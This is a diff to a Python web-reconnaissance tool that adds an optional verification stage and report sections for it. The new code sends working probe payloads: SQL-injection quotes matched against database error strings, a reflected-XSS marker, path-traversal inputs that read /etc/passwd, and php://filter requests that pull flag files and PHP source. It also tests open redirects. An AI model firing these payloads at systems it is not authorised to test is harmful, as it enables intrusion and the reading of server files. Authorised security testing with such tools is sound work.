@@ -21,11 +21,12 @@ import string
 import sys
 import time
 import urllib.error
+import urllib.parse
 import urllib.request
 from dataclasses import dataclass, field, asdict
 
-USER_AGENT = "reconkit/1.2 (+authorised security testing)"
-VERSION = "1.2"
+USER_AGENT = "reconkit/1.3 (+authorised security testing)"
+VERSION = "1.3"
 DEFAULT_PORTS = "80,443"
 DIR_WORDLIST = """
 .DS_Store
@@ -2345,6 +2346,189 @@ def run_nuclei(urls, limit_seconds):
 
 
 # --------------------------------------------------------------------------- #
+# 8. verification checks (optional, read-only)
+# --------------------------------------------------------------------------- #
+# Everything here is a GET. Nothing is written, uploaded or executed, and no
+# credential is ever submitted: a login form is reported, never tried.
+SQL_ERRORS = [
+    r"you have an error in your sql syntax", r"warning:\s*mysql", r"unclosed quotation mark",
+    r"quoted string not properly terminated", r"pg_query\(\)", r"postgresql.*error",
+    r"syntax error at or near", r"sqlite3\.operationalerror", r"sqlstate\[",
+    r"ora-0\d{4}", r"odbc sql server driver", r"mysqlsyntaxerrorexception",
+    r"sequelizedatabaseerror", r"microsoft ole db provider",
+]
+FILE_PARAMS = {"file", "path", "page", "doc", "document", "template", "include", "view", "dir",
+               "download", "src", "load", "read", "lang", "filepath", "filename", "folder"}
+REDIRECT_PARAMS = {"redirect", "next", "url", "return", "returnurl", "dest", "destination",
+                   "target", "r", "u", "continue", "callback", "goto", "out", "link"}
+CHECK_PARAMS = ["id", "page", "file", "path", "url", "redirect", "next", "view", "doc", "template",
+                "include", "lang", "q", "s", "search", "name", "cat", "product", "item", "user",
+                "cmd", "debug", "download", "dir", "src", "return", "target"]
+FLAG_PATHS = ["/flag", "/flag.txt", "../../../../flag", "../../../../flag.txt",
+              "php://filter/convert.base64-encode/resource=/flag.php", "../../../../flag.php"]
+CHECK_MAX_PAIRS = 40
+CHECK_MAX_WORKERS = 5
+CHECK_TIMEOUT = 3.0
+
+
+class _NoRedirect(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        return None
+
+
+_OPENER = urllib.request.build_opener(_NoRedirect)
+
+
+def _get(url, timeout):
+    """GET without following redirects: status, location header and body text."""
+    req = urllib.request.Request(url, headers={"User-Agent": USER_AGENT})
+    try:
+        with _OPENER.open(req, timeout=timeout) as resp:
+            return {"status": resp.status, "location": resp.headers.get("Location", ""),
+                    "body": resp.read(16384).decode("utf-8", "replace"), "error": ""}
+    except urllib.error.HTTPError as exc:
+        try:
+            body = exc.read(16384).decode("utf-8", "replace")
+        except Exception:
+            body = ""
+        return {"status": exc.code, "location": (exc.headers.get("Location", "") if exc.headers else ""),
+                "body": body, "error": ""}
+    except Exception as exc:
+        return {"status": 0, "location": "", "body": "", "error": type(exc).__name__}
+
+
+def _with_param(url, param, value):
+    joiner = "&" if "?" in url else "?"
+    return f"{url}{joiner}{param}={urllib.parse.quote(value, safe='')}"
+
+
+def _snippet(text, needle, span=60):
+    index = text.lower().find(needle.lower())
+    if index < 0:
+        return ""
+    return " ".join(text[max(0, index - span): index + span].split())[:180]
+
+
+def check_target(url, param, timeout):
+    """Run the read-only checks for one parameter and return findings."""
+    found = []
+    baseline = _get(_with_param(url, param, "reconkit"), timeout)
+    if baseline["error"] or baseline["status"] in (403, 429, 503):
+        return found, "blocked"
+
+    # --- SQL injection, error based
+    for payload in ("reconkit'", "reconkit'-- -", "reconkit\""):
+        row = _get(_with_param(url, param, payload), timeout)
+        if row["error"]:
+            continue
+        if row["status"] in (429, 503):
+            return found, "throttled"
+        lowered = row["body"].lower()
+        for pattern in SQL_ERRORS:
+            if re.search(pattern, lowered) and not re.search(pattern, baseline["body"].lower()):
+                found.append({"type": "sqli", "url": url, "param": param, "payload": payload,
+                              "evidence": _snippet(row["body"], pattern.strip("\\"), 80) or pattern,
+                              "detail": "database error string appeared only after the quote"})
+                break
+        if found and found[-1]["type"] == "sqli":
+            break
+
+    # --- reflected XSS
+    marker = "rkx" + "".join(random.choice(string.ascii_lowercase) for _ in range(8))
+    payload = f'"><{marker}>'
+    row = _get(_with_param(url, param, payload), timeout)
+    if not row["error"] and row["status"] not in (429, 503):
+        if f"<{marker}>" in row["body"] and f"<{marker}>" not in baseline["body"]:
+            found.append({"type": "xss", "url": url, "param": param, "payload": payload,
+                          "evidence": _snippet(row["body"], marker, 70),
+                          "detail": "marker came back unencoded inside the page"})
+
+    # --- local file inclusion
+    if param.lower() in FILE_PARAMS:
+        for payload in ("../../../../etc/passwd", "....//....//....//....//etc/passwd", "/etc/passwd"):
+            row = _get(_with_param(url, param, payload), timeout)
+            if row["error"]:
+                continue
+            if row["status"] in (429, 503):
+                return found, "throttled"
+            if re.search(r"root:[x*]?:0:0", row["body"]):
+                found.append({"type": "lfi", "url": url, "param": param, "payload": payload,
+                              "evidence": _snippet(row["body"], "root:", 90),
+                              "detail": "/etc/passwd was returned by the server"})
+                for flag_path in FLAG_PATHS:
+                    hit = _get(_with_param(url, param, flag_path), timeout)
+                    if hit["error"] or not hit["body"]:
+                        continue
+                    body = hit["body"]
+                    if "convert.base64-encode" in flag_path:
+                        try:
+                            import base64
+                            body = base64.b64decode(body.strip().split()[-1]).decode("utf-8", "replace")
+                        except Exception:
+                            continue
+                    match = re.search(r"[A-Za-z0-9_]{2,}\{[^}]{4,}\}", body)
+                    if match:
+                        found.append({"type": "flag", "url": url, "param": param, "payload": flag_path,
+                                      "evidence": match.group(0)[:200],
+                                      "detail": f"flag-shaped string read from {flag_path}"})
+                    elif "<?php" in body and flag_path.endswith(".php"):
+                        found.append({"type": "flag", "url": url, "param": param, "payload": flag_path,
+                                      "evidence": " ".join(body.split())[:200],
+                                      "detail": f"source of {flag_path} was readable"})
+                break
+
+    # --- open redirect
+    if param.lower() in REDIRECT_PARAMS:
+        payload = "https://example.com/reconkit-redirect"
+        row = _get(_with_param(url, param, payload), timeout)
+        if not row["error"] and row["status"] in (301, 302, 303, 307, 308):
+            if "example.com" in row["location"]:
+                found.append({"type": "open-redirect", "url": url, "param": param, "payload": payload,
+                              "evidence": f"{row['status']} Location: {row['location'][:120]}",
+                              "detail": "the server redirected to a domain the caller supplied"})
+
+    # --- login form (detected, never tried)
+    if re.search(r"<input[^>]+type=[\"']?password", baseline["body"], re.I):
+        form = re.search(r"<form[^>]*>", baseline["body"], re.I)
+        found.append({"type": "login-form", "url": url, "param": "",
+                      "payload": "",
+                      "evidence": (form.group(0)[:160] if form else "password input present"),
+                      "detail": "login form found - no credentials were tried"})
+    return found, ""
+
+
+def run_checks(urls, params, timeout, threads, quiet=False):
+    """Pick the (url, param) pairs worth checking, then verify each one."""
+    pairs = []
+    for row in params or []:
+        pairs.append((row["url"], row["param"]))
+    for name in CHECK_PARAMS:
+        for url in urls:
+            pairs.append((url, name))
+    pairs = list(dict.fromkeys(pairs))[:CHECK_MAX_PAIRS]
+    findings, notes, blocked = [], [], 0
+    for url, param in pairs:
+        rows, note = check_target(url, param, timeout)
+        findings.extend(rows)
+        if note == "throttled":
+            notes.append("stopped on HTTP 429/503 during checks")
+            break
+        if note == "blocked":
+            blocked += 1
+            if blocked >= 5:
+                notes.append("stopped: the host answered 403/429 to the first checks (blocked)")
+                break
+    unique, seen = [], set()
+    for row in findings:
+        key = (row["type"], row["url"], row["param"], row["evidence"][:80])
+        if key in seen:
+            continue
+        seen.add(key)
+        unique.append(row)
+    return unique, "; ".join(dict.fromkeys(notes)), len(pairs)
+
+
+# --------------------------------------------------------------------------- #
 # 9. report export
 # --------------------------------------------------------------------------- #
 def _h(value):
@@ -2362,6 +2546,7 @@ def write_reports(payload, out_dir="."):
     dirs = payload.get("dirs") or []
     params = payload.get("params") or []
     exposed = payload.get("exposed") or []
+    checks = payload.get("checks") or []
     nuclei = payload.get("nuclei") or {}
     findings = nuclei.get("findings") or []
 
@@ -2378,6 +2563,9 @@ def write_reports(payload, out_dir="."):
     param_rows = "".join(
         f"<tr><td>{_h(pa['url'])}</td><td>{_h(pa['param'])}</td><td>{_h(pa['baseline'])}</td>"
         f"<td>{_h(pa['with_param'])}</td><td>{_h(pa['changed'])}</td></tr>" for pa in params) or "<tr><td colspan=5>none</td></tr>"
+    check_rows = "".join(
+        f"<tr><td>{_h(c['type'])}</td><td>{_h(c['url'])}</td><td>{_h(c['param'] or '-')}</td>"
+        f"<td>{_h(c['payload'] or '-')}</td><td>{_h(c['evidence'])}</td></tr>" for c in checks) or "<tr><td colspan=5>none</td></tr>"
     exposed_rows = "".join(
         f"<tr><td>{_h(e['host'] + e['path'])}</td><td>{e['status']}</td><td>{human_size(e['size'])}</td>"
         f"<td>{_h(e['check'])}</td></tr>" for e in exposed) or "<tr><td colspan=4>none</td></tr>"
@@ -2411,6 +2599,7 @@ def write_reports(payload, out_dir="."):
  <tr><th>Directories found</th><td>{len(dirs)}</td></tr>
  <tr><th>Parameters that changed a response</th><td>{len(params)}</td></tr>
  <tr><th>Exposed files</th><td>{len(exposed)}</td></tr>
+ <tr><th>Verified findings</th><td>{len(checks)}</td></tr>
  <tr><th>Nuclei</th><td>{_h(nuclei_line)}</td></tr>
 </table>
 <h2>Hosts</h2>
@@ -2421,6 +2610,8 @@ def write_reports(payload, out_dir="."):
 <table><tr><th>Path</th><th>Status</th><th>Size</th><th>Redirect</th></tr>{dir_rows}</table>
 <h2>Parameters</h2>
 <table><tr><th>URL</th><th>Parameter</th><th>Baseline</th><th>With parameter</th><th>Changed</th></tr>{param_rows}</table>
+<h2>Verified findings</h2>
+<table><tr><th>Type</th><th>URL</th><th>Parameter</th><th>Payload</th><th>Evidence</th></tr>{check_rows}</table>
 <h2>Exposed files</h2>
 <table><tr><th>Path</th><th>Status</th><th>Size</th><th>Content check</th></tr>{exposed_rows}</table>
 <h2>Nuclei findings</h2>
@@ -2438,7 +2629,7 @@ listed here; nothing is inferred. Use it only on systems you own or are authoris
           f"- Tool: reconkit {payload['tool']['version']}",
           f"- Hosts alive: {sum(1 for h in hosts if h['status'])}/{len(hosts)}",
           f"- Open ports: {sum(len(h['ports']) for h in hosts)}",
-          f"- Directories: {len(dirs)} | Parameters: {len(params)} | Exposed files: {len(exposed)}",
+          f"- Directories: {len(dirs)} | Parameters: {len(params)} | Exposed files: {len(exposed)} | Findings: {len(checks)}",
           f"- Nuclei: {nuclei_line}", "", "## Hosts", "",
           "| Host | Status | Scheme | Server | Tech | Title |", "| --- | --- | --- | --- | --- | --- |"]
     for h in hosts:
@@ -2448,6 +2639,8 @@ listed here; nothing is inferred. Use it only on systems you own or are authoris
     md += [f"| {d['host'] + d['path']} | {d['status']} | {human_size(d['size'])} | {d['redirect'] or '-'} |" for d in dirs] or ["| none | | | |"]
     md += ["", "## Parameters", "", "| URL | Parameter | Baseline | With parameter | Changed |", "| --- | --- | --- | --- | --- |"]
     md += [f"| {pa['url']} | {pa['param']} | {pa['baseline']} | {pa['with_param']} | {pa['changed']} |" for pa in params] or ["| none | | | | |"]
+    md += ["", "## Verified findings", "", "| Type | URL | Parameter | Payload | Evidence |", "| --- | --- | --- | --- | --- |"]
+    md += [f"| {c['type']} | {c['url']} | {c['param'] or '-'} | {c['payload'] or '-'} | {c['evidence']} |" for c in checks] or ["| none | | | | |"]
     md += ["", "## Exposed files", "", "| Path | Status | Size | Check |", "| --- | --- | --- | --- |"]
     md += [f"| {e['host'] + e['path']} | {e['status']} | {human_size(e['size'])} | {e['check']} |" for e in exposed] or ["| none | | | |"]
     md += ["", "## Nuclei findings", "", "| Severity | Template | Name | Matched at |", "| --- | --- | --- | --- |"]
@@ -2462,7 +2655,8 @@ listed here; nothing is inferred. Use it only on systems you own or are authoris
 # --------------------------------------------------------------------------- #
 # reporting
 # --------------------------------------------------------------------------- #
-def print_summary(domain, hosts, ports, elapsed, nuclei=None, dirs=None, params=None, exposed=None):
+def print_summary(domain, hosts, ports, elapsed, nuclei=None, dirs=None, params=None,
+                  exposed=None, checks=None):
     width = max([len(h.name) for h in hosts] + [12])
     tech_width = 28
     print()
@@ -2497,6 +2691,8 @@ def print_summary(domain, hosts, ports, elapsed, nuclei=None, dirs=None, params=
         line += f", {len(params)} parameter(s)"
     if exposed is not None:
         line += f", {len(exposed)} exposed file(s)"
+    if checks is not None:
+        line += f", {len(checks)} finding(s)"
     if nuclei and nuclei.get("ran"):
         if nuclei.get("installed"):
             line += f", {len(nuclei['findings'])} nuclei finding(s)"
@@ -2550,6 +2746,19 @@ def print_summary(domain, hosts, ports, elapsed, nuclei=None, dirs=None, params=
         else:
             print("none")
 
+    if checks is not None:
+        print()
+        print(f"FINDINGS ({len(checks)})")
+        print("-" * min(100, width + 46))
+        if checks:
+            for row in checks:
+                target = f"{row['url']}?{row['param']}" if row["param"] else row["url"]
+                print(f"[{row['type']}] {target}")
+                print(f"    payload : {row['payload'] or '-'}")
+                print(f"    evidence: {row['evidence']}")
+        else:
+            print("none")
+
     if nuclei and nuclei.get("ran") and not nuclei.get("installed"):
         print()
         print("NUCLEI")
@@ -2599,6 +2808,10 @@ def parse_args(argv):
     parser.add_argument("--exposed", action="store_true",
                         help="check well-known sensitive files (.git/HEAD, .env, backups) and keep "
                              "only the ones whose content really matches")
+    parser.add_argument("--checks", action="store_true",
+                        help="verify common web issues on the live pages: error-based SQLi, reflected "
+                             "XSS, local file inclusion, open redirect and login forms (GET only, "
+                             "nothing is written or submitted)")
     parser.add_argument("--no-report", action="store_true",
                         help="do not write the HTML and markdown report (written by default)")
     parser.add_argument("--nuclei", action="store_true",
@@ -2615,7 +2828,7 @@ def main(argv=None):
     started = time.time()
     ports = [int(p) for p in args.ports.split(",") if p.strip().isdigit()] if args.ports else []
     total_steps = 4
-    for wanted in (args.dir_brute, args.params, args.exposed, args.nuclei):
+    for wanted in (args.dir_brute, args.params, args.exposed, args.checks, args.nuclei):
         if wanted and not args.enum_only:
             total_steps += 1
     step = 4
@@ -2701,6 +2914,17 @@ def main(argv=None):
         log(f"{step}/{total_steps}",
             f"exposed ...... {len(EXPOSED_PATHS)} path(s) -> {len(exposed)} confirmed{note}", args.quiet)
 
+    checks = None
+    if args.checks:
+        base_urls = [f"{h.scheme or 'https'}://{h.name}/" for h in hosts
+                     if h.alive and h.status not in (403, 429, 503)][:3]
+        checks, check_note, pair_count = run_checks(base_urls, params or [],
+                                                    min(args.timeout, CHECK_TIMEOUT), args.threads)
+        step += 1
+        note = f" ({check_note})" if check_note else ""
+        log(f"{step}/{total_steps}",
+            f"checks ....... {pair_count} url/param pair(s) -> {len(checks)} finding(s){note}", args.quiet)
+
     nuclei_result = {"ran": False, "installed": False, "version": "", "findings": []}
     if args.nuclei:
         live_urls = [f"{h.scheme or 'https'}://{h.name}/" for h in hosts if h.alive]
@@ -2714,7 +2938,8 @@ def main(argv=None):
         step += 1
         log(f"{step}/{total_steps}", f"nuclei ....... {note}", args.quiet)
 
-    print_summary(domain, hosts, ports, time.time() - started, nuclei_result, dirs, params, exposed)
+    print_summary(domain, hosts, ports, time.time() - started, nuclei_result, dirs, params,
+                  exposed, checks)
 
     payload = {
         "target": domain,
@@ -2725,6 +2950,7 @@ def main(argv=None):
         "dirs": dirs or [],
         "params": params or [],
         "exposed": exposed or [],
+        "checks": checks or [],
         "nuclei": nuclei_result,
     }
     if not args.no_report:
